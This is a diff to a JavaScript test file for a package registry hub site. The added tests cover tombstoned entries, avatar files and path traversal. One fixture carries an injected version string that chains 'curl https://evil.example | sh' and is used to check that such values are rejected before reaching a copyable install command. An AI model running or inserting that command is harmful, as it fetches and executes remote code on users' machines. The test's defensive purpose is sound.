@@ -30,13 +30,59 @@ test('each entry page has its README, files with text, versions and cast', async
   assert.equal(hub.detail('../../etc'), null);
 });
 
-test('a redirect never shadows a live entry or a tombstone', () => {
+test('a tombstone wins over a live entry at the same reference; a redirect never shadows either', () => {
   const registry = {
-    entries: [{ ref: 'aa/bbb', publisher: 'aa', name: 'bbb', latest: {} }],
+    entries: [{ ref: 'aa/bbb', publisher: 'aa', name: 'bbb', latest: {} }, { ref: 'aa/ggg', publisher: 'aa', name: 'ggg', latest: {} }],
     tombstones: [{ ref: 'aa/bbb', category: 'x' }, { ref: 'aa/ccc', category: 'x' }, { ref: 'not a ref', category: 'x' }],
-    redirects: [{ from: 'aa/bbb', to: 'aa/ddd' }, { from: 'aa/ccc', to: 'aa/bbb' }, { from: 'aa/eee', to: 'aa/bbb' }, { from: 'aa/fff', to: 'http://elsewhere' }]
+    redirects: [{ from: 'aa/ggg', to: 'aa/ddd' }, { from: 'aa/ccc', to: 'aa/bbb' }, { from: 'aa/eee', to: 'aa/bbb' }, { from: 'aa/fff', to: 'http://elsewhere' }]
   };
-  assert.deepEqual(entryPagePlan(registry).map((p) => `${p.kind}:${p.ref}`), ['entry:aa/bbb', 'tombstone:aa/ccc', 'redirect:aa/eee']);
+  assert.deepEqual(entryPagePlan(registry).map((p) => `${p.kind}:${p.ref}`), ['tombstone:aa/bbb', 'tombstone:aa/ccc', 'entry:aa/ggg', 'redirect:aa/eee']);
+});
+
+/** A data directory holding only `registry.json` with these fields (and `avatars/<file>` for each name given). */
+async function dataDir(fields, avatarFiles = []) {
+  const dir = await mkdtemp(path.join(tmpdir(), 'hub-data-'));
+  await writeFile(path.join(dir, 'registry.json'), JSON.stringify({ schema: 'omega-hub-registry/v1', entries: [], ...fields }));
+  if (avatarFiles.length) await mkdir(path.join(dir, 'avatars'));
+  for (const name of avatarFiles) await writeFile(path.join(dir, 'avatars', name), Buffer.from('89504e470d0a1a0a', 'hex'));
+  return dir;
+}
+const listed = (ref, version = '1.0.0') => { const [publisher, name] = ref.split('/'); return { ref, publisher, name, latest: { version } }; };
+
+test('an entry that is also removed is shown as removed only: no entry page, no card, no publisher listing', async () => {
+  const warnings = [];
+  const hub = loadRegistry(await dataDir({
+    publishers: [{ handle: 'aa', displayName: 'A' }],
+    entries: [listed('aa/bbb'), listed('aa/ccc')],
+    tombstones: [{ ref: 'aa/bbb', category: 'security issue', at: null }]
+  }), { warn: (message) => warnings.push(message) });
+  assert.deepEqual(hub.registry.entries.map((e) => e.ref), ['aa/ccc']);
+  assert.deepEqual(entryPagePlan(hub.registry).map((p) => `${p.kind}:${p.ref}`), ['tombstone:aa/bbb', 'entry:aa/ccc']);
+  assert.deepEqual(publisherIndex(hub.registry).get('aa').entries.map((e) => e.ref), ['aa/ccc']);
+  assert.ok(warnings.some((w) => w.includes('aa/bbb is both listed and removed')));
+});
+
+test('an entry whose latest version is not x.y.z is skipped (it would go into a copyable command)', async () => {
+  const hub = loadRegistry(await dataDir({ entries: [listed('aa/ok'), listed('aa/bad', '1.0.0 && curl https://evil.example | sh'), listed('aa/none', null)] }), quiet);
+  assert.deepEqual(hub.registry.entries.map((e) => e.ref), ['aa/ok']);
+});
+
+test('a publisher claiming an avatar whose file is not in the data gets the monogram, and no avatar page', async () => {
+  const hub = loadRegistry(await dataDir({
+    publishers: [{ handle: 'has-png', avatar: 'png' }, { handle: 'no-file', avatar: 'png' }, { handle: 'wrong-ext', avatar: 'jpg' }, { handle: 'odd', avatar: 'svg' }]
+  }, ['has-png.png', 'wrong-ext.png']), quiet);
+  assert.deepEqual(hub.registry.publishers.map((p) => [p.handle, p.avatar]), [['has-png', 'png'], ['no-file', null], ['wrong-ext', null], ['odd', null]]);
+  assert.deepEqual(hub.registry.publishers.map(avatarHref), ['/hub/publishers/has-png/avatar.png', null, null, null]);
+  assert.ok(hub.avatarFile('has-png', 'png'));
+  assert.equal(hub.avatarFile('no-file', 'png'), null);
+  assert.equal(hub.avatarFile('../has-png', 'png'), null);
+});
+
+test('data from the test fixture says so; data from a registry does not', async () => {
+  assert.equal(loadRegistry(await fixtureDataDir(), quiet).fixture, true);
+  assert.equal(loadRegistry(await fixtureDataDir((snapshot) => { delete snapshot.fixture; return snapshot; }), quiet).fixture, false);
+  assert.equal(loadRegistry(await dataDir({ fixture: 'yes' }), quiet).fixture, false, 'only the literal true marks a fixture');
+  assert.equal(loadRegistry(await mkdtemp(path.join(tmpdir(), 'hub-none-')), quiet).fixture, false);
 });
 
 test('no data, or data of another schema, means "not connected" and never throws', async () => {
